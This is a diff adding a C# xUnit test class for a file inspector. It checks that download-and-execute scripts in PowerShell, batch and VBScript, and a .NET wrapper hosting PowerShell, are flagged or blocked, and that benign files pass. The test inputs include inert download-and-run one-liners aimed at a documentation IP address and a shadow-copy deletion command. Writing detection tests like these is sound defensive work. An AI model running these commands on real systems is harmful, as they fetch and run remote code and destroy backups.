@@ -1,0 +1,108 @@
+using System.Text;
+using Xunit;
+
+namespace FileInspectorX.Tests;
+
+// Inert samples: nothing here runs, and URLs use the 203.0.113.0/24 documentation range.
+public class ScriptDetectionTests
+{
+    [Theory]
+    [InlineData("update.ps1", "iwr http://203.0.113.7/p -UseBasicParsing | iex\r\n")]
+    [InlineData("update.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe %TEMP%\\a.exe\r\nstart \"\" %TEMP%\\a.exe\r\n")]
+    [InlineData("update.vbs", "Set x = CreateObject(\"MSXML2.XMLHTTP\")\r\nx.Open \"GET\", \"http://203.0.113.7/a.exe\", False\r\nx.Send\r\nSet st = CreateObject(\"ADODB.Stream\")\r\nst.SaveToFile \"C:\\Users\\Public\\a.exe\", 2\r\nCreateObject(\"WScript.Shell\").Run \"C:\\Users\\Public\\a.exe\"\r\n")]
+    public void Inspect_ScriptThatDownloadsAndRuns_IsNotAllowed(string name, string content)
+    {
+        var assessment = InspectText(name, content).Assessment!;
+
+        Assert.Contains("Script.DownloadExecute", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_PowerShellDownloadString_IsNotLabelledLua()
+    {
+        var analysis = InspectText("get.ps1", "$t = (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')\r\n");
+
+        Assert.Contains("Script.WebDownload", analysis.Assessment!.Codes);
+        Assert.DoesNotContain("Script.LuaExec", analysis.Assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_DocumentationDescribingDownloadAndRun_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("Module.xml", "<?xml version=\"1.0\"?>\r\n<doc><member name=\"M:Scan\"><summary>Flags scripts that call Invoke-WebRequest and pipe the result to Invoke-Expression, or use Start-Process.</summary></member></doc>\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_BatchFileThatLaunchesPowerShell_StaysBatchAndAllowed()
+    {
+        var analysis = InspectText("Pester.bat", "@echo off\r\nSET DIR=%~dp0%\r\nif '%1'=='/?' goto usage\r\n@PowerShell -NonInteractive -NoProfile -Command \"& Import-Module '%DIR%Pester.psm1'; & { Invoke-Pester -EnableExit }\"\r\ngoto :eof\r\n:usage\r\necho Usage\r\n");
+
+        Assert.Equal("bat", analysis.DetectedExtension);
+        Assert.DoesNotContain("Type.DangerousMismatch", analysis.Assessment!.Codes);
+        Assert.Equal(AssessmentDecision.Allow, analysis.Assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_PowerShellTypesXmlWithScriptBlocks_StaysXml()
+    {
+        var analysis = InspectText("types.ps1xml", "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n<Types><Type><Name>System.IO.FileInfo</Name><Members><ScriptProperty><Name>Mode</Name><GetScriptBlock>Get-Item $this | Select-Object -ExpandProperty Mode | Write-Output</GetScriptBlock></ScriptProperty></Members></Type></Types>\r\n");
+
+        Assert.Equal("xml", analysis.DetectedExtension);
+        Assert.Equal(AssessmentDecision.Allow, analysis.Assessment!.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ShadowCopyDeletionAlone_Warns()
+    {
+        var assessment = InspectText("cleanup.cmd", "@echo off\r\nvssadmin delete shadows /all /quiet\r\n").Assessment!;
+
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_DotNetProgramHostingPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var script = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("UpdateHelper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("DotNet.PowerShellHost", analysis.Assessment!.Codes);
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment.Codes);
+        Assert.Equal(AssessmentDecision.Block, analysis.Assessment.Decision);
+    }
+
+    private static FileAnalysis InspectText(string name, string content) => InspectBytes(name, Encoding.UTF8.GetBytes(content));
+
+    private static FileAnalysis InspectBytes(string name, byte[] content)
+    {
+        var directory = Directory.CreateDirectory(Path.Combine(Path.GetTempPath(), "FileInspectorX-" + Guid.NewGuid().ToString("N")));
+        try
+        {
+            var path = Path.Combine(directory.FullName, name);
+            File.WriteAllBytes(path, content);
+            return FileInspector.Inspect(path);
+        }
+        finally
+        {
+            try { directory.Delete(true); } catch { }
+        }
+    }
+
+    // A minimal PE32 marked as managed (CLR data directory set), followed by an ASCII assembly reference
+    // and a UTF-16 user string, the way a compiled PowerShell wrapper stores them.
+    private static byte[] CreateDotNetPe(string assemblyReference, string userString)
+    {
+        var pe = TestHelpers.CreateMinimalPe();
+        BitConverter.GetBytes(16u).CopyTo(pe, 0x98 + 0x5C);      // NumberOfRvaAndSizes
+        BitConverter.GetBytes(0x2000u).CopyTo(pe, 0x98 + 0x60 + 14 * 8);     // CLR header RVA
+        BitConverter.GetBytes(0x48u).CopyTo(pe, 0x98 + 0x60 + 14 * 8 + 4);   // CLR header size
+        var bytes = new List<byte>(pe);
+        bytes.AddRange(Encoding.ASCII.GetBytes("\0" + assemblyReference + "\0"));
+        bytes.AddRange(Encoding.Unicode.GetBytes("\0" + userString + "\0"));
+        return bytes.ToArray();
+    }
+}
